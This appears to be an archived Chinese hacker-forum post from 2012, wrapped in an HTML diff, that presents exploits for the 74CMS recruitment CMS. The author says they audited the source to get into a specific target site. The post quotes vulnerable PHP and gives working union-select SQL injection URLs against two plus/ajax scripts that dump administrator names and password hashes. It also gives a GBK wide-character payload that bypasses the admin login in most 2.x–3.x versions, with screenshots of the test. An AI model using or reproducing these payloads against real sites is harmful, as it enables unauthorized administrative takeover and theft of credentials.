@@ -1,0 +1,280 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>74CMS人才系统 v3.2 注射 &amp; 全版本通杀进后台</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>74CMS人才系统 v3.2 注射 &amp; 全版本通杀进后台</h1>
+
+<div class="meta">
+
+作者：Rices
+
+<br>
+
+发布时间：2012-06-26 02:29:23
+
+<br>
+
+浏览：9583
+
+&nbsp;&nbsp;
+
+评论：57
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">74CMS人才系统 v3.2 注射 &amp; 全版本通杀进后台</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-06-26 02:29:23</span>
+<span class="meta_comments"><a href="articles-20447.html#comments">57</a></span>
+                        <span class="meta_author"><a href="members-profile-5336.html" title="Rices" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Rices</a></span>
+                        <span class="meta_eyes">9583</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><font color="Red">因为某站用的这个系统&nbsp;&nbsp;旁站也无从下手 所以就下了份源码来读</font><img src="images/smilies/default/bq85.gif" smilieid="458" border="0" alt=""><br>
+<br>
+<font color="Blue">整套程序过滤的还是比较全面的&nbsp;&nbsp;不过所有版本都是GBK编码是他的硬伤&nbsp;&nbsp;但是基本上字符串入库的时候作者都使用了iconv来把提交过来的数据编码转换成utf8<br>
+所以利用宽字符注入就没办法了&nbsp;&nbsp;但是过滤完善仅限3.2版本之前&nbsp; &nbsp;最新的3.2版本plus目录多了几个文件&nbsp;&nbsp;不知道是不是换了程序员了... 先上两个白痴注入吧~<br>
+<br>
+注射1: \plus\ajax_officebuilding.php (16行)</font><div id="code0"><pre><code class="php">if($act == 'alphabet')<br>
+{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$alphabet=trim($_GET['x']); //笑嘻嘻&nbsp;&nbsp;肯定是换程序员了 不解释<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (!empty($alphabet))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+$result = $db-&gt;query("select * from ".table('category')." where c_alias='QS_officebuilding' AND c_index='{$alphabet}' "); //笑嘻嘻<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;while($row = $db-&gt;fetch_array($result))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if ($listtype=="li")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $htm.="&lt;li&nbsp;&nbsp;title=\"{$row['c_name']}\" id=\"{$row['c_id']}\"&gt;{$row['c_name']}&lt;/li&gt;";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; else<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $htm.="&lt;li&gt;&lt;a href=\"?officebuildingid={$row['c_id']}\" title=\"{$row['c_note']}\" class=\"vtip\"&gt;{$row['c_name']}&lt;/a&gt;&lt;span&gt;{$row['stat_jobs']}&lt;/span&gt;&lt;/li&gt;";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (empty($htm))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$htm="&lt;span class=\"noinfo\"&gt;没有找到首字母为：&lt;span&gt;{$alphabet}&lt;/span&gt;&nbsp;&nbsp;的写字楼！&lt;/span&gt;";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$htm.="&lt;script type=\"text/javascript\"&gt; vtip();&lt;/script&gt;";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit($htm);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+}</code></pre></div><font color="Blue">注射2: \plus\ajax_street.php (16行)</font><div id="code1"><pre><code class="php">if($act == 'alphabet')<br>
+{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$alphabet=trim($_GET['x']);&nbsp;&nbsp;//几乎和上面一个注入一模一样的&nbsp;&nbsp;不多说了<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (!empty($alphabet))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+$result = $db-&gt;query("select * from ".table('category')." where c_alias='QS_street' AND c_index='{$alphabet}' ");//笑嘻嘻<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;while($row = $db-&gt;fetch_array($result))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if ($listtype=="li")<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $htm.="&lt;li&nbsp;&nbsp;title=\"{$row['c_name']}\" id=\"{$row['c_id']}\"&gt;{$row['c_name']}&lt;/li&gt;";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; else<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $htm.="&lt;li&gt;&lt;a href=\"?streetid={$row['c_id']}\" title=\"{$row['c_note']}\" class=\"vtip\"&gt;{$row['c_name']}&lt;/a&gt;&lt;span&gt;{$row['stat_jobs']}&lt;/span&gt;&lt;/li&gt;";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (empty($htm))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$htm="&lt;span class=\"noinfo\"&gt;没有找到首字母为：&lt;span&gt;{$alphabet}&lt;/span&gt;&nbsp;&nbsp;的道路！&lt;/span&gt;";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit($htm);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+}</code></pre></div><font color="Blue">EXP:</font><br>
+<div class="quote"><blockquote>1. plus/ajax_officebuilding.php?act=alphabet&amp;x=11%d5'%20union%20select%201,2,3,concat(0x3C2F613E20),5,6,7,concat(0x3C623E5E5F5E203C2F623E,admin_name,0x3A,pwd,0x3C623E205E5F5E3C2F623E),9%20from%20qs_admin%23<br>
+2. plus/ajax_street.php?act=alphabet&amp;x=11%d5'%20union%20select%201,2,3,concat(0x3C2F613E20),5,6,7,concat(0x3C623E5E5F5E203C2F623E,admin_name,0x3A,pwd,0x3C623E205E5F5E3C2F623E),9%20from%20qs_admin%23</blockquote></div><br>
+
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1206/1206260143e0c9f28fe673a941.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1206/1206260143e0c9f28fe673a941.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<font color="Blue">读过这程序的应该都知道有注入也是白搭 因为hash解不出来 我没仔细看他的密码加密方式 反正是多次加密的 试了十几个一个都没解出来....<br>
+所以得来点杀伤力大的&nbsp;&nbsp;不然不是白搞了吗&nbsp;&nbsp;随后批量搜索了一些危险函数 执行 变量覆盖 写文件神马的 都没什么好的发现&nbsp;&nbsp;继续把目标转向后台&nbsp;&nbsp;立马就笑嘻嘻了~~</font><br>
+<br>
+<font color="Blue">\admin\admin_login.php (42行)</font><div id="code2"><pre><code class="php">elseif($act == 'do_login')<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; header("Expires: Mon, 26 Jul 1997 05:00:00 GMT");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; header("Cache-Control: no-cache, must-revalidate");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; header("Pragma: no-cache");<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; $admin_name = isset($_POST['admin_name']) ? trim($_POST['admin_name']) : ''; //没过滤~~~<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; $admin_pwd = isset($_POST['admin_pwd']) ? trim($_POST['admin_pwd']) : '';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $postcaptcha = isset($_POST['postcaptcha']) ? $_POST['postcaptcha'] : '';<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; $remember = isset($_POST['rememberme']) ? intval($_POST['rememberme']) : 0;<br>
+<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; if($admin_name == '')<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; header("Location:?act=login&amp;err=".urlencode('用户名不能为空'));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; exit();<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; elseif($admin_pwd == '')<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; header("Location:?act=login&amp;err=".urlencode('密码不能为空'));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; exit();<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $captcha=get_cache('captcha');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(empty($postcaptcha) &amp;&amp; $captcha['verify_adminlogin']=='1')<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; header("Location:?act=login&amp;err=".urlencode('验证码不能为空'));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit();<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ($captcha['verify_adminlogin']=='1' &amp;&amp; strcasecmp($_SESSION['imageCaptcha_content'],$postcaptcha)!=0)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; write_log("&lt;span style=\"color:#FF0000\"&gt;验证码填写错误&lt;/span&gt;",$admin_name,2);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; header("Location:?act=login&amp;err=".urlencode('验证码填写错误'));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; elseif(check_admin($admin_name,$admin_pwd)) //关键函数&nbsp;&nbsp;直接带入进去了<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; update_admin_info($admin_name);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; write_log("成功登录",$admin_name);<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($remember == 1)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $admininfo=get_admin_one($admin_name);<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; setcookie('Qishi[admin_id]', $_SESSION['admin_id'], time()+86400, $QS_cookiepath, $QS_cookiedomain);<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; setcookie('Qishi[admin_name]', $admin_name, time()+86400, $QS_cookiepath, $QS_cookiedomain);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; setcookie('Qishi[admin_pwd]', md5($admin_name.$admininfo['pwd'].$admininfo['pwd_hash'].$QS_pwdhash), time()+86400, $QS_cookiepath, $QS_cookiedomain);<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; else<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; write_log("&lt;span style=\"color:#FF0000\"&gt;用户名或密码错误&lt;/span&gt;",$admin_name,2);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; header("Location:?act=login&amp;err=".urlencode('用户名或密码错误'));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit();<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+header("Location: admin_index.php"); <br>
+}</code></pre></div><font color="Blue">继续追下check_admin函数: \admin\include\admin_common.fun.php (197行)</font><div id="code3"><pre><code class="php">function check_admin($name,$pwd)<br>
+{<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; global $db,$QS_pwdhash;<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $admin=get_admin_one($name); //先把程序name带入了这个函数进行了一次查询<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $md5_pwd=md5($pwd.$admin['pwd_hash'].$QS_pwdhash);<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; $row = $db-&gt;getone("SELECT COUNT(*) AS num FROM ".table('admin')." WHERE admin_name='$name' and pwd ='".$md5_pwd."' "); //继续查询<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; if($row['num'] &gt; 0){<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return true;<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; }else{<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return false;<br>
+ &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}</code></pre></div><font color="Blue">再看看get_admin_one函数: \admin\include\admin_common.fun.php (237行)</font><div id="code4"><pre><code class="php">function get_admin_one($username){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; global $db;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $sql = "select * from ".table('admin')." where admin_name = '".$username."' LIMIT 1"; //同样直接查询了<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return $db-&gt;getone($sql);<br>
+}</code></pre></div><font color="Blue">get_admin_one函数和check_admin函数都是直接就带入查询了&nbsp;&nbsp;除了POST开头被addslashes函数过滤过一次&nbsp;&nbsp;但是在宽字符面前这些都是浮云~~ <br>
+so... 直接向 admin_login.php?act=do_login 构造以下POST语句就能直接进后台了~~&nbsp;&nbsp;当然前提你得有后台路径:</font><br>
+<div class="quote"><blockquote>admin_name=fuckyou%d5' or 1=1%23&amp;admin_pwd=1 </blockquote></div><br>
+
+<br>
+<font color="Blue">EXP测试:</font><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1206/12062602140dd8c15bdcbbfbaf.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1206/12062602140dd8c15bdcbbfbaf.gif" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<font color="Blue">测试了下2.x-3.x所有版本都能直接进后台 1.x没人用了 所以没测试&nbsp;&nbsp;貌似这程序一直都是gbk版本 为啥这么久都没人发现呢&nbsp;&nbsp;是没发现还是不发呢 = =</font><br>
+<br>
+<font color="Red"><strong>免跨省声明: <br>
+1. 以上所有言语非本人所写 也非本人所想 如果用于非法更与本人无关!<br>
+2. 以上所有工具非本人所写 也非本人所想 如果用于非法更与本人无关!<br>
+3. 本人由于被不明外星物种控制所以被迫"发表以上内容"&nbsp;&nbsp;其内容并非本人本意!!</strong></font><br>
+<br>
+</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/53/36_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5336.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">Rices</span></a><span class="posts">154篇文章</span><span class="posts">2133篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
